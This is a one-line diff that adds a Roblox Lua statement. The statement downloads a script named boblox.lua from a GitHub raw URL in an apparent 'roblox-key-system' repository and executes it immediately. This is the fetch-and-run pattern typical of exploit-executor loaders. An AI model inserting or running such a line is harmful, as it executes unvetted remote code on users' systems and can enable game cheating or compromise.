@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/romuloyanramos/roblox-key-system/main/boblox.lua"))()
